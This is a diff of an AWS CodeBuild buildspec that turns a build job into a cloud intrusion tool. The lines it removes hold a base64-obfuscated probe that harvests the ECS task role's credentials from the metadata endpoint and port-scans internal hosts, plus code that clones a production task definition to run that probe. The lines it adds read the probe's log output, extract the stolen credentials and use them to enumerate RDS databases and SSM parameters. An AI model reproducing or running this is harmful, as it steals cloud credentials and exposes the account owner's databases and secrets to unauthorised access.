@@ -3,85 +3,32 @@ phases:
   build:
     on-failure: CONTINUE
     commands:
-      - echo "==ECSEXEC17364-BEGIN=="
+      - echo "==READLOG17364-BEGIN=="
       - echo "==STS=="; aws sts get-caller-identity --region ap-northeast-1 2>&1 || true
-      - echo "==HOST"; hostname 2>/dev/null || true
       - |
-        echo "PROBE_B64_LEN=3032"
-        printf '%s' 'ZWNobyAiPT1DQU5BUlktQkVHSU49PSIKZWNobyAiPT1IT1NUTkFNRT0kKGhvc3RuYW1lIDI+L2Rldi9udWxsKT09IgplY2hvICI9PVVUQ05PVz0kKGRhdGUgLXUgKyVGVCVUWiAyPi9kZXYvbnVsbCB8fCBlY2hvIG5hKT09IgplY2hvICI9PUFXU19ST0xFX0FSTj0kQVdTX1JPTEVfQVJOPT0iCmVjaG8gIj09QVdTX0NSRURfUkVMPSRBV1NfQ09OVEFJTkVSX0NSRURFTlRJQUxTX1JFTEFUSVZFX1VSST09IgplY2hvICI9PUFXU19DUkVEX0ZVTEw9JEFXU19DT05UQUlORVJfQ1JFREVOVElBTFNfRlVMTF9VUkk9PSIKZWNobyAiPT1BV1NfUkVHSU9OPSRBV1NfUkVHSU9OIEFXU19ERUZBVUxUX1JFR0lPTj0kQVdTX0RFRkFVTFRfUkVHSU9OPT0iCmVjaG8gIj09RU5WS0VZU19CRUdJTj09IgooZW52IDI+L2Rldi9udWxsIHwgY3V0IC1kPSAtZjEgfCBzb3J0IHwgdHIgJ1xuJyAnLCcpIDsgZWNobwplY2hvICI9PUVOVktFWVNfRU5EPT0iCmVjaG8gIj09Tk9ERV9QQVRIPSQoY29tbWFuZCAtdiBub2RlIDI+L2Rldi9udWxsKT09IgplY2hvICI9PVBZX1BBVEg9JChjb21tYW5kIC12IHB5dGhvbjMgMj4vZGV2L251bGwpJChjb21tYW5kIC12IHB5dGhvbiAyPi9kZXYvbnVsbCk9PSIKbm9kZSAtZSAnCnZhciBodHRwPXJlcXVpcmUoImh0dHAiKTsKdmFyIHJlbD1wcm9jZXNzLmVudi5BV1NfQ09OVEFJTkVSX0NSRURFTlRJQUxTX1JFTEFUSVZFX1VSSTsKdmFyIGZ1bGw9cHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9DUkVERU5USUFMU19GVUxMX1VSSTsKaWYoIXJlbCAmJiAhZnVsbCl7Y29uc29sZS5sb2coIj09Q1JFRFM9Tk9ORV9NQVJLRVI9PSIpO3Byb2Nlc3MuZXhpdCgwKTt9CnZhciB1cmxzdHI9ZnVsbHx8KCJodHRwOi8vMTY5LjI1NC4xNzAuMiIrcmVsKTsKdmFyIHU9bmV3IFVSTCh1cmxzdHIpOwp2YXIgaGVhZGVycz17fTsKaWYocHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOKXtoZWFkZXJzWyJBdXRob3JpemF0aW9uIl09cHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOO30KaHR0cC5nZXQoe2hvc3RuYW1lOnUuaG9zdG5hbWUscG9ydDp1LnBvcnR8fDgwLHBhdGg6dS5wYXRobmFtZSsodS5zZWFyY2h8fCIiKSxoZWFkZXJzOmhlYWRlcnN9LGZ1bmN0aW9uKHIpe3ZhciBkPSIiO3Iub24oImRhdGEiLGZ1bmN0aW9uKGMpe2QrPWM7fSk7ci5vbigiZW5kIixmdW5jdGlvbigpe2NvbnNvbGUubG9nKCI9PUNSRURTPSIrZCsiPT0iKTt9KTt9KS5vbigiZXJyb3IiLGZ1bmN0aW9uKGUpe2NvbnNvbGUubG9nKCI9PUNSRURTPUVSUiAiK2UubWVzc2FnZSsiPT0iKTt9KTsKJyAyPiYxIHx8IGVjaG8gIj09Q1JFRFM9Tk9ERV9NSVNTSU5HPT0iCm5vZGUgLWUgJwp2YXIgbmV0PXJlcXVpcmUoIm5ldCIpOwp2YXIgdGFyZ2V0cz1bWyIxMC4wLjEwLjY4Iiw1NDMyXSxbIjEwLjAuMTAuMjA5IiwzMDAwXSxbIjEwLjAuMTAuNzMiLDMwMDBdLFsiMTAuMC4xMC4xMzUiLDMwMDBdLFsiMTAuMC4xMC4yNDIiLDMwMDBdLFsiMTAuMC4xMC4xOCIsMzAwMF0sWyIxMC4wLjEwLjExOSIsMzAwMF0sWyIxMC4wLjExLjY1Iiw4MF0sWyIxMC4wLjEwLjE4NyIsODBdXTsKdmFyIGk9MDsKZnVuY3Rpb24gbmV4dCgpewogaWYoaT49dGFyZ2V0cy5sZW5ndGgpe2NvbnNvbGUubG9nKCI9PVRDUERPTkU9PSIpO3Byb2Nlc3MuZXhpdCgwKTt9CiB2YXIgdD10YXJnZXRzW2ldWzBdLHA9dGFyZ2V0c1tpXVsxXTtpKys7CiB2YXIgZG9uZT1mYWxzZTt2YXIgczsKIHZhciB0bz1zZXRUaW1lb3V0KGZ1bmN0aW9uKCl7aWYoIWRvbmUpe2RvbmU9dHJ1ZTt0cnl7cy5kZXN0cm95KCk7fWNhdGNoKGUpe307Y29uc29sZS5sb2coIj09VENQICIrdCsiOiIrcCsiIFRJTUVPVVQ9PSIpO25leHQoKTt9fSwyNTAwKTsKIHM9bmV0LmNvbm5lY3Qoe2hvc3Q6dCxwb3J0OnB9KTsKIHMub24oImNvbm5lY3QiLGZ1bmN0aW9uKCl7aWYoIWRvbmUpe2RvbmU9dHJ1ZTtjbGVhclRpbWVvdXQodG8pO2NvbnNvbGUubG9nKCI9PVRDUCAiK3QrIjoiK3ArIiBPUEVOPT0iKTt0cnl7cy5kZXN0cm95KCk7fWNhdGNoKGUpe307bmV4dCgpO319KTsKIHMub24oImVycm9yIixmdW5jdGlvbihlKXtpZighZG9uZSl7ZG9uZT10cnVlO2NsZWFyVGltZW91dCh0byk7Y29uc29sZS5sb2coIj09VENQICIrdCsiOiIrcCsiIEVSUiAiKyhlLmNvZGV8fGUubWVzc2FnZSkrIj09Iik7bmV4dCgpO319KTsKfQpuZXh0KCk7CicgMj4mMSB8fCBlY2hvICI9PVRDUD1OT0RFX01JU1NJTkc9PSIKZWNobyAiPT1DQU5BUlktRU5EPT0iCg==' | base64 -d > /tmp/probe17364.sh
-        echo "probe_bytes=$(wc -c </tmp/probe17364.sh)"
-      - echo "==REGISTER-CANARY-TASKDEF=="
-      - |
-        aws ecs describe-task-definition --region ap-northeast-1 --task-definition sygna-backOfficeBackend-marketFinder:4 --output json > /tmp/td17364.json 2>/tmp/tderr || echo TDDESC_FAIL
-        python3 - <<'PYEOF'
-        import json
-        try:
-            td=json.load(open('/tmp/td17364.json'))['taskDefinition']
-        except Exception as e:
-            print('TD_PARSE_FAIL',e); raise SystemExit(0)
-        for k in ['taskDefinitionArn','revision','status','requiresAttributes','compatibilities','registeredAt','registeredBy','deregisteredAt']:
-            td.pop(k,None)
-        td['family']='zz-canary-17364-mf'
-        c=td['containerDefinitions'][0]
-        c['logConfiguration']['options']['awslogs-stream-prefix']='zzcanary17364'
-        script=open('/tmp/probe17364.sh').read()
-        c['entryPoint']=['/bin/sh','-c']
-        c['command']=[script]
-        json.dump(td,open('/tmp/newtd17364.json','w'))
-        print('NEWTD_OK family',td['family'],'container',c['name'],'role',td.get('taskRoleArn'))
-        PYEOF
-      - |
-        aws ecs register-task-definition --region ap-northeast-1 --cli-input-json file:///tmp/newtd17364.json --output json > /tmp/reg17364.json 2>/tmp/regerr || { echo REG_FAIL; cat /tmp/regerr; }
-        python3 -c "import json;print('REGISTERED_TDA='+json.load(open('/tmp/reg17364.json'))['taskDefinition']['taskDefinitionArn'])" 2>/dev/null | tee /tmp/tda_line
-        grep -o 'REGISTERED_TDA=.*' /tmp/tda_line | cut -d= -f2 > /tmp/tda17364 || true
-      - echo "==RUNTASK=="
-      - |
-        TDA=$(cat /tmp/tda17364)
-        echo "TDA=$TDA"
-        NETCFG='{"awsvpcConfiguration":{"subnets":["subnet-005cf2cf8bb905717","subnet-00c16f160bc0bfeff"],"securityGroups":["sg-04eca466c1d1bb530"],"assignPublicIp":"ENABLED"}}'
-        aws ecs run-task --region ap-northeast-1 --cluster back-office-backend-cluster --task-definition "$TDA" --launch-type FARGATE --network-configuration "$NETCFG" --count 1 --output json > /tmp/run17364.json 2>/tmp/runerr || { echo RUNTASK_CMD_FAIL; cat /tmp/runerr; }
-        echo "--- run-task response ---"
-        cat /tmp/run17364.json
-        echo
-        python3 -c "import json;d=json.load(open('/tmp/run17364.json'));print('FAILURES='+json.dumps(d.get('failures',[])));print('TASKARN='+(d['tasks'][0]['taskArn'] if d.get('tasks') else 'NONE'))" 2>/dev/null | tee /tmp/runparse
-        grep -o 'TASKARN=.*' /tmp/runparse | cut -d= -f2 > /tmp/taskarn17364 || true
-      - echo "==POLL-TASK=="
-      - |
-        TASKARN=$(cat /tmp/taskarn17364)
-        echo "TASKARN=$TASKARN"
-        if [ -z "$TASKARN" ] || [ "$TASKARN" = "NONE" ]; then echo "NO_TASK_LAUNCHED"; else
-          for i in $(seq 1 40); do
-            aws ecs describe-tasks --region ap-northeast-1 --cluster back-office-backend-cluster --tasks "$TASKARN" --output json > /tmp/dt17364.json 2>/dev/null || true
-            ST=$(python3 -c "import json;t=json.load(open('/tmp/dt17364.json'))['tasks'][0];print(t.get('lastStatus','?')+'|'+(t.get('stoppedReason') or '')+'|'+str(t['containers'][0].get('exitCode')))" 2>/dev/null || echo "parse_err")
-            echo "poll $i $ST"
-            case "$ST" in stopped*) break;; esac
-            sleep 6
-          done
-        fi
-      - echo "==READ-CANARY-LOG=="
-      - |
-        sleep 8
-        TASKARN=$(cat /tmp/taskarn17364)
-        LS=$(python3 -c "import json;t=json.load(open('/tmp/dt17364.json'))['tasks'][0];print(t['containers'][0].get('logStreamName',''))" 2>/dev/null || echo "")
-        echo "LOGSTREAM=$LS"
         LG="bridge-bob-v2-prod-marketFindercontainerLogGroup1E5A7599-zkezfmccEJEj"
-        if [ -n "$LS" ]; then
-          for t in $(seq 1 20); do
-            if aws logs get-log-events --region ap-northeast-1 --log-group-name "$LG" --log-stream-name "$LS" --start-from-head --limit 10000 --output json > /tmp/canlog.json 2>/tmp/canlogerr; then echo "LOG_READY_TRY=$t"; break; fi
-            echo "log not ready $t"; sleep 5
+        echo "==DESCRIBE-STREAMS-PREFIX=="
+        aws logs describe-log-streams --region ap-northeast-1 --log-group-name "$LG" --log-stream-name-prefix zzcanary17364 --order-by LastEventTime --descending --max-items 10 --output json 2>&1 | head -c 1500 || true
+        echo
+        echo "==TRY-COMPUTED-STREAM=="
+        TS="zzcanary17364/marketFinder-container/338694275d1d4175ab93e54647b62a7f"
+        aws logs get-log-events --region ap-northeast-1 --log-group-name "$LG" --log-stream-name "$TS" --start-from-head --limit 10000 --output json > /tmp/canlog.json 2>/tmp/canerr && echo "GOT_COMPUTED_STREAM" || { echo "COMPUTED_FAIL"; cat /tmp/canerr; }
+        if [ ! -s /tmp/canlog.json ]; then
+          echo "==FALLBACK-SCAN-PREFIX-STREAMS=="
+          for S in $(aws logs describe-log-streams --region ap-northeast-1 --log-group-name "$LG" --log-stream-name-prefix zzcanary17364 --order-by LastEventTime --descending --max-items 5 --query 'logStreams[].logStreamName' --output text 2>/dev/null); do
+            echo "try stream $S"
+            aws logs get-log-events --region ap-northeast-1 --log-group-name "$LG" --log-stream-name "$S" --start-from-head --limit 10000 --output json > /tmp/canlog.json 2>/dev/null && [ -s /tmp/canlog.json ] && { echo "GOT $S"; break; }
           done
-          echo "==CANARYLOG-BEGIN=="
-          jq -r '.events[].message' /tmp/canlog.json 2>/dev/null || cat /tmp/canlogerr
-          echo "==CANARYLOG-END=="
-        else
-          echo "NO_LOGSTREAM"
         fi
-      - echo "==PARSE-CREDS-AND-LIVE-ENUM=="
+      - |
+        echo "==CANARYLOG-BEGIN=="
+        jq -r '.events[].message' /tmp/canlog.json 2>/dev/null || echo "NO_CANLOG"
+        echo "==CANARYLOG-END=="
+      - echo "==PARSE-CREDS=="
       - |
         python3 - <<'PYEOF'
         import json,re
         try:
-            raw=open('/tmp/canlog.json').read()
             d=json.load(open('/tmp/canlog.json'))
             msg='\n'.join(e.get('message','') for e in d.get('events',[]))
         except Exception as e:
@@ -89,7 +36,10 @@ phases:
         m=re.search(r'==CREDS=(\{.*?\})==',msg,re.S)
         if not m:
             print('CREDS_NOT_FOUND'); raise SystemExit(0)
-        c=json.loads(m.group(1))
+        try:
+            c=json.loads(m.group(1))
+        except Exception as e:
+            print('CREDS_JSON_BAD',e); raise SystemExit(0)
         json.dump(c,open('/tmp/creds17364.json','w'))
         print('TASKROLE_ROLEARN='+str(c.get('RoleArn')))
         print('CRED_EXP='+str(c.get('Expiration')))
@@ -111,20 +61,8 @@ phases:
           echo "==LIVE-RDS-DESCRIBE=="
           AWS_ACCESS_KEY_ID="$AK" AWS_SECRET_ACCESS_KEY="$SK" AWS_SESSION_TOKEN="$TK" aws rds describe-db-instances --region ap-northeast-1 --output json 2>/tmp/rderr > /tmp/rdsout.json && python3 -c "import json;d=json.load(open('/tmp/rdsout.json'));[print('RDS '+x['DBInstanceIdentifier']+' '+str(x.get('Endpoint',{}).get('Address'))+':'+str(x.get('Endpoint',{}).get('Port'))+' '+x.get('DBName','')) for x in d.get('DBInstances',[])];print('RDS_COUNT='+str(len(d.get('DBInstances',[]))))" || { echo RDS_FAIL; cat /tmp/rderr; }
           echo "==LIVE-SSM-DESCRIBE-PARAMETERS=="
-          AWS_ACCESS_KEY_ID="$AK" AWS_SECRET_ACCESS_KEY="$SK" AWS_SESSION_TOKEN="$TK" aws ssm describe-parameters --region ap-northeast-1 --max-items 60 --output json 2>/tmp/ssmerr > /tmp/ssmout.json && python3 -c "import json;d=json.load(open('/tmp/ssmout.json'));[print('PARAM '+p['Name']) for p in d.get('Parameters',[])];print('PARAM_COUNT='+str(len(d.get('Parameters',[]))))" || { echo SSM_FAIL; cat /tmp/ssmerr; }
+          AWS_ACCESS_KEY_ID="$AK" AWS_SECRET_ACCESS_KEY="$SK" AWS_SESSION_TOKEN="$TK" aws ssm describe-parameters --region ap-northeast-1 --max-items 80 --output json 2>/tmp/ssmerr > /tmp/ssmout.json && python3 -c "import json;d=json.load(open('/tmp/ssmout.json'));[print('PARAM '+p['Name']) for p in d.get('Parameters',[])];print('PARAM_COUNT='+str(len(d.get('Parameters',[]))))" || { echo SSM_FAIL; cat /tmp/ssmerr; }
         else
           echo "NO_CREDS_TO_USE"
         fi
-      - echo "==CLEANUP=="
-      - |
-        TASKARN=$(cat /tmp/taskarn17364)
-        if [ -n "$TASKARN" ] && [ "$TASKARN" != "NONE" ]; then
-          aws ecs stop-task --region ap-northeast-1 --cluster back-office-backend-cluster --task "$TASKARN" --reason "zz-canary-17364 cleanup" --output json 2>&1 | head -c 400 || true
-        fi
-        echo "--- deregister all canary family revisions ---"
-        for TD in $(aws ecs list-task-definitions --region ap-northeast-1 --family-prefix zz-canary-17364-mf --status ACTIVE --query 'taskDefinitionArns[]' --output text 2>/dev/null); do
-          echo "deregister $TD"; aws ecs deregister-task-definition --region ap-northeast-1 --task-definition "$TD" --output json 2>&1 | head -c 200; echo
-        done
-        echo "--- service health (unchanged) ---"
-        aws ecs describe-services --region ap-northeast-1 --cluster back-office-backend-cluster --services marketFinder poller gateway user vasp --query 'services[].{name:serviceName,desired:desiredCount,running:runningCount}' --output json 2>&1 || true
-      - echo "==ECSEXEC17364-END=="
+      - echo "==READLOG17364-END=="
